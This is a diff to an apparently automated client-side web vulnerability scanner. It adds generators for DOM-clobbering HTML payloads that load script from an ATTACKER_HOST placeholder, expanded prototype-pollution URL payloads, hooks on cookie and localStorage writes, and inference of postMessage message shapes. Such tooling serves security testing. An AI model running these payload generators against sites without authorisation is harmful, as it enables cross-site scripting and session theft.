@@ -86,6 +86,126 @@ def mine_comment_hints(text):
     return out
 
 
+GADGET_ATTR_RES = (
+    re.compile(r"\[\s*data-([a-z0-9][a-z0-9\-]{0,40})"),
+    re.compile(r"(?:get|has)Attribute\(\s*[\"']data-([a-z0-9][a-z0-9\-]{0,40})[\"']"),
+    re.compile(r"\.(?:data|attr)\(\s*[\"'](?:data-)?([a-z][a-z0-9\-]{0,40})[\"']\s*\)"),
+)
+GADGET_DATASET_RE = re.compile(r"\.dataset\s*(?:\.\s*([A-Za-z_$][\w$]{0,40})"
+                               r"|\[\s*[\"']([A-Za-z_$][\w$]{0,40})[\"']\s*\])")
+GADGET_ATTR_MAX = 8
+
+
+def attr_gadget_names(text):
+    out = []
+    t = (text or "")[:1500000]
+    for rx in GADGET_ATTR_RES:
+        for m in rx.finditer(t):
+            n = m.group(1).lower()
+            if n not in out:
+                out.append(n)
+    for m in GADGET_DATASET_RE.finditer(t):
+        camel = m.group(1) or m.group(2)
+        n = re.sub(r"([A-Z])", lambda x: "-" + x.group(1).lower(), camel)
+        if n not in out:
+            out.append(n)
+    return out[:GADGET_ATTR_MAX]
+
+
+CLOBBER_SKIP = frozenset((
+    "location", "document", "navigator", "console", "localStorage", "sessionStorage",
+    "history", "JSON", "Math", "performance", "screen", "parent", "top", "opener", "frames",
+    "crypto", "chrome", "jQuery", "$", "angular", "React", "Vue", "window", "self",
+    "globalThis", "Object", "Array", "String", "Number", "Date", "Promise", "Symbol",
+    "event", "name", "length", "origin", "this", "module", "exports", "require", "define",
+    "undefined", "null", "dataLayer", "google", "ga", "gtag", "fetch", "XMLHttpRequest",
+    "addEventListener", "setTimeout", "requestAnimationFrame", "getComputedStyle",
+    "matchMedia", "innerWidth", "innerHeight", "scrollY", "pageYOffset", "onload",
+))
+CLOBBER_ALIAS_RE = re.compile(
+    r"(?:var|let|const)\s+([A-Za-z_$][\w$]{0,40})\s*=\s*(?:(?:window|self|globalThis)\s*\.\s*)?"
+    r"([A-Za-z_$][\w$]{0,40})\s*\|\|")
+CLOBBER_GLOBAL_RES = (
+    re.compile(r"(?:window|self|globalThis)\s*\.\s*([A-Za-z_$][\w$]{0,40})\s*(?:\|\||&&|\?|\))"),
+    re.compile(r"typeof\s+(?:window\s*\.\s*)?([A-Za-z_$][\w$]{0,40})\s*[!=]==?\s*''"),
+    re.compile(r"(?:window|self|globalThis)\s*\.\s*([A-Za-z_$][\w$]{0,40})\s*\.\s*[A-Za-z_$]"),
+)
+CLOBBER_GLOBALS = 6
+CLOBBER_PROPS = 4
+
+
+def clobber_targets(text):
+    t = re.sub(r"\"[^\"\n]*\"|'[^'\n]*'", "''", (text or "")[:800000])
+    aliases = {}
+    order = []
+    for m in CLOBBER_ALIAS_RE.finditer(t):
+        alias, g = m.group(1), m.group(2)
+        if g in CLOBBER_SKIP:
+            continue
+        aliases.setdefault(g, set()).add(alias)
+        if g not in order:
+            order.append(g)
+    for rx in CLOBBER_GLOBAL_RES:
+        for m in rx.finditer(t):
+            g = m.group(1)
+            if g in CLOBBER_SKIP or g in order:
+                continue
+            order.append(g)
+    out = []
+    for g in order[:CLOBBER_GLOBALS]:
+        props = []
+        for nm in [g] + sorted(aliases.get(g, ())):
+            for m in re.finditer(r"(?<![\w$.])" + re.escape(nm)
+                                 + r"\s*\.\s*([A-Za-z_$][\w$]{0,40})(?!\s*\()", t):
+                p = m.group(1)
+                if p not in props:
+                    props.append(p)
+            for m in re.finditer(r"\.\s*" + re.escape(nm)
+                                 + r"\s*\.\s*([A-Za-z_$][\w$]{0,40})(?!\s*\()", t):
+                p = m.group(1)
+                if p not in props:
+                    props.append(p)
+        out.append((g, props[:CLOBBER_PROPS]))
+    return out
+
+
+def clobber_payloads(targets, m):
+    u = "https://%s/%s/x.js" % (ATTACKER_HOST, m)
+    two = ['<img name="currentScript" src="%s">' % u]
+    one = []
+    for g, props in targets:
+        if props:
+            two.append('<a id="%s"></a>' % g)
+            for p in props:
+                two.append('<a id="%s" name="%s" href="%s"></a>' % (g, p, u))
+        one.append('<a id="%s" href="%s"></a>' % (g, u))
+    out = ["".join(two)]
+    if one:
+        out.append("".join(one))
+    return out
+
+
+TEMPLATE_WRAPS = (("{{", "}}"), ("[[", "]]"), ("${", "}"), ("#{", "}"), ("<%=", "%>"),
+                  ("{%", "%}"), ("[%", "%]"))
+_SCRIPT_BLOCK_RE = re.compile(r"<(script|style)\b[^>]*>.*?</\1\s*>", re.IGNORECASE | re.DOTALL)
+
+
+def template_wraps(doc_text, script_text=""):
+    doc = doc_text or ""
+    markup = _SCRIPT_BLOCK_RE.sub(" ", doc)
+    code = doc + "\n" + (script_text or "")
+    out = []
+    for a, b in TEMPLATE_WRAPS:
+        if a == "{{":
+            hit = a in code or "\\{\\{" in code
+        else:
+            hit = (a in markup and b in markup[markup.find(a) + len(a):]) \
+                or any((q + a + q) in code and (q + b + q) in code for q in "\"'`")
+        if hit:
+            out.append((a, b))
+    return out
+
+
 def mine_param_names(text, limit=60):
     out = []
     seen = set()
@@ -161,12 +281,33 @@ HOOK_JS = r"""
       return gi.apply(this, arguments);
     };
   } catch (e) {}
+  window.__xtw = window.__xtw || [];
+  const recw = (kind, n, v) => {
+    const s = has(v);
+    if (s === null) return;
+    try {
+      const i = s.indexOf(PFX);
+      const r = {k: kind, n: String(n).slice(0, 80), val: s.slice(Math.max(0, i - 40), i + 80)};
+      if (window.__xtw.length < 40) window.__xtw.push(r);
+      try { console.debug('__xtw:' + JSON.stringify(r)); } catch (e) {}
+    } catch (e) {}
+  };
+  try {
+    const si = Storage.prototype.setItem;
+    Storage.prototype.setItem = function (k, v) {
+      try { recw((this === window.sessionStorage) ? 'e' : 'l', k, v); } catch (e) {}
+      return si.apply(this, arguments);
+    };
+  } catch (e) {}
   try {
     const cd = Object.getOwnPropertyDescriptor(Document.prototype, 'cookie');
     if (cd && cd.get && cd.configurable) {
       Object.defineProperty(Document.prototype, 'cookie', {
         get() { try { window.__xts.c = true; } catch (e) {} return cd.get.call(this); },
-        set(v) { return cd.set.call(this, v); }, configurable: true, enumerable: cd.enumerable});
+        set(v) {
+          try { const s = String(v); recw('c', s.split('=')[0].trim(), s); } catch (e) {}
+          return cd.set.call(this, v);
+        }, configurable: true, enumerable: cd.enumerable});
     }
   } catch (e) {}
   try {
@@ -318,6 +459,51 @@ def new_prefix():
     return "xt" + secrets.token_hex(3)
 
 
+WRITER_KINDS = ("q", "f", "h", "k", "s", "p")
+
+STORE_SNAP_JS = r"""(pfx) => {
+  const out = [];
+  const cut = (s) => { const i = s.indexOf(pfx); return s.slice(Math.max(0, i - 40), i + 80); };
+  const scan = (st, kind) => {
+    try {
+      for (let i = 0; i < st.length && out.length < 40; i++) {
+        const k = st.key(i);
+        const v = String(st.getItem(k));
+        if (v.indexOf(pfx) >= 0) out.push({k: kind, n: String(k).slice(0, 80), val: cut(v)});
+      }
+    } catch (e) {}
+  };
+  scan(window.localStorage, 'l');
+  scan(window.sessionStorage, 'e');
+  try {
+    for (const part of String(document.cookie).split(';')) {
+      let v = part;
+      try { v = decodeURIComponent(part); } catch (e) {}
+      if (v.indexOf(pfx) >= 0 && out.length < 40)
+        out.push({k: 'c', n: part.split('=')[0].trim().slice(0, 80), val: cut(v)});
+    }
+  } catch (e) {}
+  return out;
+}"""
+
+
+def writes_from(plan, console_lines):
+    out = []
+    for line in console_lines or []:
+        if not line.startswith("__xtw:"):
+            continue
+        try:
+            r = json.loads(line[6:])
+        except Exception:
+            continue
+        val = r.get("val") or ""
+        for c, src in plan.canaries.items():
+            if c in val and src[0] in WRITER_KINDS:
+                out.append({"kind": r.get("k"), "key": r.get("n"), "source": src})
+                break
+    return out
+
+
 def hook_script(prefix):
     return HOOK_JS.replace("__PFX__", json.dumps(prefix))
 
@@ -415,6 +601,9 @@ class Plan:
 
 STRUCT_LEAVES = 6
 PP_PROPS = 40
+KEEP_HINT_RE = re.compile(r"(?:indexOf|includes|startsWith|endsWith|match|test|search)\s*\(\s*"
+                          r"(?:window\.|document\.)?(?:location\.(?:host|hostname|origin)|"
+                          r"document\.domain|domain)|location\.(?:host|hostname|origin)\s*\)")
 PP_HINT_RE = re.compile(r"URLSearchParams|location\s*\.\s*(?:search|hash|href)|deparam|parseQuery"
                         r"|querystring|\bqs\b|extend\(|merge\(|assign\(")
 
@@ -537,10 +726,18 @@ def pp_url(url, values):
         qs.append("__proto__[%s]=%s" % (ep, ev))
         qs.append("__proto__.%s=%s" % (ep, ev))
         qs.append("constructor[prototype][%s]=%s" % (ep, ev))
+        qs.append("constructor.prototype.%s=%s" % (ep, ev))
     query = "&".join(([parts.query] if parts.query else []) + qs)
-    if not frag:
-        frag = "&".join("__proto__[%s]=%s" % (quote(p, safe=""), frag_quote(v))
-                        for p, v in values.items())
+    if not frag or "=" in frag:
+        fs = [frag] if frag else []
+        for p, v in values.items():
+            ep = quote(p, safe="")
+            fv = frag_quote(v)
+            fs.append("__proto__[%s]=%s" % (ep, fv))
+            fs.append("__proto__.%s=%s" % (ep, fv))
+            fs.append("constructor[prototype][%s]=%s" % (ep, fv))
+            fs.append("constructor.prototype.%s=%s" % (ep, fv))
+        frag = "&".join(fs)
     return urlunsplit((parts.scheme, parts.netloc, parts.path, query, frag))
 
 
@@ -590,6 +787,12 @@ ORIGIN_LIT_RE = re.compile(
     r"""|/((?:\\.|[^/\n]){2,80})/[a-z]*\s*\.\s*(?:test|exec)\(\s*[\w$.]*origin\b""")
 
 
+HOSTISH_LIT_RE = re.compile(
+    r"""\.\s*(?:endsWith|includes|indexOf|startsWith|lastIndexOf)\(\s*["'`]"""
+    r"""((?:https?://)?\.?[A-Za-z0-9\-]+(?:\.[A-Za-z0-9\-]+)+)["'`]"""
+    r"""|[!=]==?\s*["'`]((?:https?://)?[A-Za-z0-9\-]+(?:\.[A-Za-z0-9\-]+)+)["'`]""")
+
+
 def _partial_host(lit):
     h = re.sub(r"\\(.)", r"\1", lit or "")
     h = re.sub(r"^\^?(?:https?\??:)?/*", "", h).rstrip("$/")
@@ -604,6 +807,11 @@ def mine_handler_hosts(text, limit=4, page_text=""):
     for m in ORIGIN_LIT_RE.finditer(text):
         h = _partial_host(m.group(1) or m.group(2) or m.group(3))
         if h and h not in out and len(out) < limit:
+            out.append(h)
+
+    for m in HOSTISH_LIT_RE.finditer(text):
+        h = _partial_host(m.group(1) or m.group(2))
+        if h and "." in h and h not in out and len(out) < limit:
             out.append(h)
 
     def take(blob):
@@ -685,26 +893,159 @@ def mine_msg_shapes(sources):
         for k in (sw or ["type", "action"])[:2]:
             if (k, m.group(1)) not in pairs:
                 pairs.append((k, m.group(1)))
+    for m in MSG_NUM_RE.finditer(bare):
+        k = m.group(1)
+        v = {"true": True, "false": False}.get(m.group(2))
+        if v is None:
+            v = int(m.group(2))
+        if k not in MSG_SKIP_PROPS and k not in ("typeof", "i", "j") and (k, v) not in pairs:
+            pairs.append((k, v))
     keys = list(dict.fromkeys(props[:14] + list(MSG_STD_KEYS)))
     for k, _ in pairs:
         if k not in keys and k not in MSG_SKIP_PROPS:
             keys.append(k)
     extra = [k for k in keys if k not in MSG_STD_KEYS]
+    chains = _msg_chains(bare)
+
+    def nest(sh):
+        for path in chains:
+            cur = sh
+            for i, k in enumerate(path):
+                last = i == len(path) - 1
+                if last:
+                    if not isinstance(cur.get(k), dict):
+                        cur[k] = sh.get(k, MSG_SLOT) if not isinstance(sh.get(k), dict) \
+                            else MSG_SLOT
+                else:
+                    if not isinstance(cur.get(k), dict):
+                        cur[k] = {}
+                    cur = cur[k]
+        return sh
+
     shapes = []
+    for arr in _msg_arrays(text):
+        shapes.append(arr)
     if extra:
-        shapes.append({k: MSG_SLOT for k in keys})
+        shapes.append(nest({k: MSG_SLOT for k in keys}))
+    const = {}
+    for k, v in pairs:
+        const.setdefault(k, v)
+    if len(const) >= 2:
+        sh = {x: MSG_SLOT for x in keys}
+        sh.update(const)
+        sh = nest(sh)
+        if sh not in shapes:
+            shapes.append(sh)
     for k, v in pairs:
         sh = {x: MSG_SLOT for x in keys}
         sh[k] = v
+        sh = nest(sh)
         if sh not in shapes:
             shapes.append(sh)
         if len(shapes) >= MSG_SHAPES_MAX:
             break
-    return shapes
+    return shapes[:MSG_SHAPES_MAX]
+
+
+MSG_NUM_RE = re.compile(r"([A-Za-z_$][\w$]{0,30})\s*(?:\]\s*)?===?\s*(\d{1,6}|true|false)\b")
+MSG_ROOT_RE = re.compile(
+    r"(?:var|let|const)\s+([A-Za-z_$][\w$]{0,30})\s*=\s*(?:JSON\s*\.\s*parse\s*\(\s*)?"
+    r"(?:[A-Za-z_$][\w$]*\s*\.\s*data\b|(?:window\s*\.\s*)?name\b)")
+MSG_IDX_LIT_RE = re.compile(r"""\[\s*(\d)\s*\]\s*===?\s*["']([^"'\n]{1,60})["']""")
+MSG_IDX_RE = re.compile(r"\[\s*(\d)\s*\]")
+MSG_CHAIN_MAX = 6
+
+
+def _msg_chains(bare):
+    roots = [r"[A-Za-z_$][\w$]*\s*\.\s*data"]
+    for m in MSG_ROOT_RE.finditer(bare):
+        roots.append(r"(?<![\w$.])" + re.escape(m.group(1)))
+    out = []
+    for root in roots:
+        for m in re.finditer(root + r"((?:\s*\.\s*[A-Za-z_$][\w$]{0,30}){2,4})(\s*\()?", bare):
+            path = [x.strip() for x in m.group(1).split(".") if x.strip()]
+            if m.group(2):
+                path = path[:-1]
+            while path and path[-1] in MSG_SKIP_PROPS:
+                path = path[:-1]
+            if len(path) >= 2 and not any(p in MSG_SKIP_PROPS for p in path) \
+                    and path not in out:
+                out.append(path)
+            if len(out) >= MSG_CHAIN_MAX:
+                return out
+    return out
+
+
+def _msg_arrays(text):
+    idx = [int(m.group(1)) for m in MSG_IDX_RE.finditer(text)]
+    if not idx or ("isArray" not in text and len(set(idx)) < 2):
+        return []
+    n = min(max(idx) + 1, 6)
+    lits = {}
+    for m in MSG_IDX_LIT_RE.finditer(text):
+        if re.search(r"typeof\s+[\w$.]*$", text[max(0, m.start() - 40):m.start()]):
+            continue
+        if MSG_DENY_RE.search(m.group(2)) and not MSG_NOTICE_RE.search(m.group(2)):
+            return []
+        lits.setdefault(int(m.group(1)), m.group(2))
+    return [[lits.get(i, MSG_SLOT) for i in range(n)]]
+
+
+MSG_NOTICE_RE = re.compile(
+    r"(?:done|complete[d]?|finished|success|ready|loaded|result|response|status|closed"
+    r"|bitti|tamam|hazir|sonuc|durum|yuklendi)$", re.IGNORECASE)
+
+
+def msg_denied(sources):
+    text = "\n".join(sources or [])[:40000]
+    out = []
+    for rx, g in ((MSG_IDX_LIT_RE, 2), (MSG_CASE_RE, 1)):
+        for m in rx.finditer(text):
+            v = m.group(g)
+            if MSG_DENY_RE.search(v) and not MSG_NOTICE_RE.search(v) and v not in out:
+                out.append(v)
+    for m in MSG_CMP_RE.finditer(text):
+        v = m.group(2) if m.group(1) else m.group(3)
+        if v and MSG_DENY_RE.search(v) and v not in out:
+            out.append(v)
+    return out[:6]
 
 
 def fill_shape(shape, value):
-    return {k: (value if v == MSG_SLOT else v) for k, v in shape.items()}
+    if shape == MSG_SLOT:
+        return value
+    if isinstance(shape, dict):
+        return {k: fill_shape(v, value) for k, v in shape.items()}
+    if isinstance(shape, list):
+        return [fill_shape(v, value) for v in shape]
+    return shape
+
+
+NAME_JSON_RE = re.compile(r"JSON\s*\.\s*parse\s*\(\s*(?:window\s*\.\s*|self\s*\.\s*)?name\b")
+NAME_SHAPES_MAX = 4
+
+
+def name_shapes(text):
+    t = text or ""
+    segs = []
+    low = t.lower()
+    for m in NAME_JSON_RE.finditer(t):
+        a = max(0, m.start() - 300)
+        b = m.end() + 900
+        op = low.rfind("<script", 0, m.start())
+        if op >= 0:
+            gt = low.find(">", op)
+            if 0 <= gt < m.start():
+                a = max(a, gt + 1)
+        cl = low.find("</script", m.end())
+        if cl >= 0:
+            b = min(b, cl)
+        segs.append(t[a:b])
+        if len(segs) >= 3:
+            break
+    if not segs:
+        return []
+    return mine_msg_shapes(segs)[:NAME_SHAPES_MAX]
 
 
 STORE_INFO_JS = r"""
